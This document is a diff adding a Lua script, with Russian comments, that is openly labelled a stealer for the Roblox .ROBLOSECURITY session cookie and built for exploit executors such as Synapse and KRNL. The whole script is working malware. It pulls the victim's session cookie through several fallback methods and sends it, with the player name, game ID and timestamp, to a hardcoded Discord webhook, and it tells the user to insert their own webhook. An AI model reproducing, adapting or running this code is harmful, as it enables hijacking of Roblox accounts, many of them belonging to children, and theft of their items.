@@ -1,0 +1,99 @@
+-- ============================================
+--  СТИЛЛЕР КУКИ .ROBLOSECURITY (XENO / SYNAPSE / KRNL)
+--  Версия: 4.0 (универсальная)
+-- ============================================
+
+-- ВСТАВЬ СВОЙ ВЕБХУК СЮДА
+local webhookURL = "https://discord.com/api/webhooks/1524444336517808258/l0T9EpNBCU5r7eZfbzdsGldBRAt3WkQlsjOcfeSlT89ExDt6eYPyizRkzpMneRQyhcwF"
+
+-- ============================================
+--  НЕ МЕНЯЙ НИЧЕГО НИЖЕ (ЕСЛИ НЕ ЗНАЕШЬ, ЧТО ДЕЛАЕШЬ)
+-- ============================================
+
+local http = game:GetService("HttpService")
+local player = game.Players.LocalPlayer
+
+-- Функция отправки в Discord
+local function sendToDiscord(text)
+    local payload = { content = text }
+    local json = http:JSONEncode(payload)
+    local headers = { ["Content-Type"] = "application/json" }
+
+    local sent = false
+
+    -- Пробуем разные методы отправки
+    if syn and syn.request then
+        pcall(function()
+            syn.request({ Url = webhookURL, Method = "POST", Headers = headers, Body = json })
+            sent = true
+        end)
+    end
+
+    if not sent and http and http.request then
+        pcall(function()
+            http.request({ Url = webhookURL, Method = "POST", Headers = headers, Body = json })
+            sent = true
+        end)
+    end
+
+    if not sent then
+        pcall(function()
+            http:PostAsync(webhookURL, json, headers)
+            sent = true
+        end)
+    end
+
+    if not sent then
+        warn("[СТИЛЛЕР] Не удалось отправить! Скопируй вручную:")
+        print(text)
+    else
+        print("[СТИЛЛЕР] Отправлено в Discord!")
+    end
+end
+
+-- Функция получения куки
+local function getCookie()
+    -- Способ 1: syn.cookie
+    if syn and syn.cookie then
+        local c = syn.cookie
+        if c and c ~= "" then return c end
+    end
+
+    -- Способ 2: HttpService:GetCookie
+    local success, c = pcall(function()
+        return http:GetCookie("https://www.roblox.com/")
+    end)
+    if success and c and c ~= "" then return c end
+
+    -- Способ 3: getrenv()
+    local env = getrenv and getrenv() or _G
+    if env and env.game and env.game:GetService then
+        local envHttp = env.game:GetService("HttpService")
+        if envHttp then
+            local envC = envHttp:GetCookie("https://www.roblox.com/")
+            if envC and envC ~= "" then return envC end
+        end
+    end
+
+    return nil
+end
+
+-- Основной запуск
+print("[СТИЛЛЕР] Запущен. Жду куку...")
+
+local cookie = getCookie()
+
+if cookie then
+    local msg = string.format(
+        "**КУКА ROBLOX ПЕРЕХВАЧЕНА**\n```\n%s\n```\n**Игрок:** %s\n**ID места:** %s\n**Время:** %s",
+        cookie,
+        player and player.Name or "Unknown",
+        game.GameId or "N/A",
+        os.date("%Y-%m-%d %H:%M:%S")
+    )
+    sendToDiscord(msg)
+    print("[СТИЛЛЕР] Кука найдена и отправлена!")
+else
+    sendToDiscord("ОШИБКА: Кука не найдена. Игрок: " .. (player and player.Name or "Unknown"))
+    print("[СТИЛЛЕР] Кука НЕ найдена.")
+end
